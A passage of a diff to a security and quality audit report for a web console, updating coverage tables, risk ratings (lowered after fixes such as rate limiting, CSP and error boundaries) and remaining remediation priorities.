+| Complete recording → RecordingList updates | Static analysis | ✅ Live update path present | `/topic/recordings` push plus 15-second polling fallback |
+| Navigate away from unsaved channel edit | Static analysis | ✅ Guarded | `useBlocker` + confirmation modal present |
+| Page crash (component throw) → recovery | Static analysis + unit tests | ⚠ Partial recovery | Global `ErrorBoundary` fallback present; reset-key recovery logic is unit-tested, but there is still no route-local recovery |
+| STOMP heartbeat idle → proxy timeout → reconnect | Static analysis | ✅ Heartbeat negotiation present | 10-second client/server heartbeat configured; reconnect semantics still not live-tested |
+| Auth credential XSS read from browser storage | Static analysis | ✅ Mitigated | No Web Storage auth secrets in active frontend source; CSP present |
 | Install JMBE → live progress via STOMP | Static analysis | ✅ Topic wiring present | In-controller publish pattern confirmed |
 | Calibrate tuner → live progress via STOMP | Static analysis | ✅ CalibrationSection subscribes correctly | |
 | RadioReference import → playlist update | Static analysis | ✅ Import flow present | |
-| Rate limit flood on channel start | Static analysis | ❌ Unprotected | F-03 — no limiter on ChannelController |
-| POST /recordings/decode with large .bits file | Static analysis | ⚠ No rate limit | CPU exhaustion possible |
+| Rate limit flood on channel start | Static analysis | ✅ Protected | `ChannelController` limiter present; no live saturation test performed |
+| POST /recordings/decode with large .bits file | Controller test + source review | ✅ Protected | `MutationRateLimitedControllerTest` covers the 429 path; no saturation benchmark was performed |
 
 ---
 
 ## 9. Risk Summary
 
-### Release Risk: **HIGH** (for public beta), **MEDIUM** (for trusted-LAN internal use)
+### Release Risk: **LOW-MEDIUM** (for public beta), **LOW** (for trusted-LAN internal use)
 
-The absence of F-01 (ErrorBoundary) alone makes this unsuitable for a public release. Any unhandled render error causes a full UI crash with no recovery path. For a trusted-LAN deployment where the operator controls the browser, this is a known and manageable risk if the operator knows to reload.
+The original release-blocking gap around a missing global `ErrorBoundary` is closed, and the most concrete follow-up risks from the prior audit pass have been reduced by auth/decode rate limiting, diagnostics contract cleanup, generated-client adoption on key surfaces, and baseline Playwright coverage. Remaining beta risk now comes from partial generated-client migration, limited live browser coverage outside auth/diagnostics, and a few lower-severity operational gaps rather than from a single catastrophic failure mode.
 
-### Data-Loss Risk: **HIGH**
+### Data-Loss Risk: **LOW**
 
-F-02 (dirty-form) is a near-guaranteed data-loss experience for any operator who modifies configuration. There is no workflow where a new user would not accidentally discard changes on their first session.
+The major unsaved-edit gaps identified by this audit are now covered. Residual risk comes mostly from future regression potential rather than a known active data-loss path.
 
-### Regression Risk: **MEDIUM**
+### Regression Risk: **LOW-MEDIUM**
 
-F-11 (hand-maintained API client) is the primary regression driver. Each backend change that is not reflected in `client.ts` compiles silently and fails at runtime. TypeScript `strict` mode catches shape mismatches but only where types are actually declared.
+F-11 (partial generated-client migration) is still the primary regression driver. The risk is lower than in the original audit state because auth/system/diagnostics/calibration now flow through generated operations, but unmigrated wrapper surfaces can still drift silently if regeneration and wrapper cleanup do not happen together.
 
-### Operational Risk: **MEDIUM**
+### Operational Risk: **LOW**
 
-F-10 (no STOMP heartbeat) creates silent message loss in reverse-proxy deployments. F-07 (recordings not pushed) creates 15-second blind spots. Both are low-severity individually but compound into a "missing data" experience for operators.
+The prior silent-loss risk from missing STOMP heartbeats is reduced now that the client and server negotiate 10-second heartbeats, and focused live validation exercised the auth/diagnostics baseline. Remaining operational risk comes primarily from the lack of live reverse-proxy testing and incomplete end-to-end coverage of the broader console.
 
 ### Concurrency and Integrity Risk: **LOW**
 
 FX-thread serialization via `FxThreadHelper` is sound. Double-submit is possible but results in a conflict error rather than silent data corruption.
 
-### Security Risk: **HIGH** (for internet-facing), **MEDIUM** (for LAN)
+### Security Risk: **MEDIUM** (for internet-facing), **LOW-MEDIUM** (for LAN)
 
-For the intended LAN use case:
-- No CSP (F-06) is a high risk if user-controlled strings are ever mishandled
-- Credentials in sessionStorage (F-05) is a medium risk without an XSS vector, but sets a bad precedent
-- Missing rate limits on ChannelController / BroadcastController (F-03, F-04) are a medium risk for an untrusted LAN segment
+Relative to the original audit state:
+- CSP is now present
+- Browser auth secrets are no longer stored in Web Storage
+- Channel and broadcast mutations are rate-limited
+- Auth issuance, diagnostics report generation, and recording decode paths are now rate-limited
+
+Remaining exposure is concentrated in the intentionally `permitAll` `/ws/**` model, the query-token fallback's dependence on TLS and careful logging hygiene, and any future XSS sink that would still execute within the constrained CSP.
 
 For any internet-facing deployment (not the stated design intent), the risk escalates to Critical.
 
@@ -930,42 +1006,30 @@ For any internet-facing deployment (not the stated design intent), the risk esca
 
 | Priority | Action | Finding |
 |---|---|---|
-| P0 | Add `ErrorBoundary` to `App.tsx` wrapping all route `<Suspense>` wrappers | F-01 |
-| P0 | Add `useBlocker` / `beforeunload` guard to all editor components (`ChannelDetail`, `AliasList`, `Broadcasts`, `Settings`, all forms with unsaved state) | F-02 |
-| P0 | Inject `MutationRateLimiter` into `ChannelController` — at minimum on start, stop, create, update, delete endpoints | F-03 |
-| P0 | Inject `MutationRateLimiter` into `BroadcastController` | F-04 |
-| P1 | Move Basic auth credentials from `sessionStorage` to a module-level closure in `authStore.ts`; accept session loss on page refresh as the correct security trade-off | F-05 |
-| P1 | Add a minimum `Content-Security-Policy` header via `WebConfiguration` HTTP response interceptor or Spring Security `headers()` | F-06 |
+| P1 | Expand Playwright coverage beyond auth/diagnostics to the remaining P0 operator flows (channel control, tuner control, recordings, settings save, and at least one live transport path) | §7.14, §8 |
 
 ### Near-Term (current phase completion)
 
 | Priority | Action | Finding |
 |---|---|---|
-| P1 | Implement `/topic/recordings` — wire `RecordingService` completion events into `WebEventBridgeService`; add subscription to `RecordingList.tsx` | F-07 |
-| P1 | Build `EventController` (`GET /api/v1/events` with filters) and `EventTable` page; register `/monitoring/events` route | F-08 |
-| P2 | Add `GET /system/resources` mapping to `SystemController`; add `systemApi.getResources()` to `client.ts` | F-09 |
-| P2 | Configure STOMP heartbeat: `heartbeatIncoming: 10_000, heartbeatOutgoing: 10_000` in `stompStore.ts`; matching server heartbeat in Spring STOMP config | F-10 |
-| P2 | Create `FxThreadTimeoutException`; throw it from `FxThreadHelper`; add `@ExceptionHandler` → 503 in `GlobalExceptionHandler` | F-14 |
-| P2 | Add rate limiting to `POST /recordings/decode` (file upload / JMBE decode endpoint) | §6.15 |
-| P2 | Add `ChannelController` and `BroadcastController` `MockMvc` tests covering all mutation paths | §7.14 |
+| P2 | Continue migrating remaining `client.ts` domains to the generated SDK and keep regeneration coupled to backend API changes | F-11 |
+| P2 | Add focused controller coverage for still-uncovered web controllers (Audio, Tuner, Icon, Jmbe, Preference, Spectrum) and broader recording workflows | §7.14 |
 
 ### Structural / Architectural Follow-Ups
 
 | Priority | Action | Finding |
 |---|---|---|
-| P2 | Adopt `npm run generate-api` as the canonical source for `client.ts`; remove hand-written API types | F-11 |
-| P2 | Reconcile `calibrationApi.getStatus()` path, diagnostics report HTTP methods, and all plan-vs-client deviations against the OpenAPI spec | F-12, F-13 |
+| P2 | Keep `npm run generate-api` as the canonical source for API shape; avoid direct edits to `web/src/api/generated/` and keep the compatibility wrapper thin | F-11 |
 | P3 | Extract inline STOMP subscription logic into named hooks (`useLiveEvents`, `useChannelState`, `useSystemStatus`) for testability | F-16 |
-| P3 | Verify and document `X-Frame-Options: DENY` and `X-Content-Type-Options: nosniff` are set by `BasicAuthSecurityConfig` | §7.10 |
-| P3 | Document the `/ws/**` unauthenticated design decision in `BasicAuthSecurityConfig` with a reference to the Phase 7 JWT upgrade path | §6.1 |
+| P3 | Verify and document `X-Frame-Options: DENY` and `X-Content-Type-Options: nosniff` are set by Spring Security defaults or explicit config | §7.10 |
+| P3 | Document the `/ws/**` `permitAll` design decision in `JwtSecurityConfig` with explicit LAN-only caveats and a future authenticated-WebSocket plan | §6.1 |
 
-### Phase 7 Prerequisites
+### Remaining Phase 7 Work
 
 | Action | Dependency |
 |---|---|
-| JWT auth (`AuthController`, access + refresh tokens) | Required to fully resolve F-05 and F-06 |
-| Reverse-proxy base-path (`server.servlet.context-path` + `VITE_BASE_URL`) | Required for F-10 proxy idle-timeout context |
-| E2E suite (Playwright) covering all P0 flows | Required to close §7.14 test gap |
+| Reverse-proxy base-path (`server.servlet.context-path` + `VITE_BASE_URL`) | Required for production-style reverse-proxy deployments |
+| Broader Playwright suite covering all P0 flows | Required to close the remaining §7.14 / §8 test gap |
 | Responsive design pass | Required for tablet/mobile operators |
 
 ---
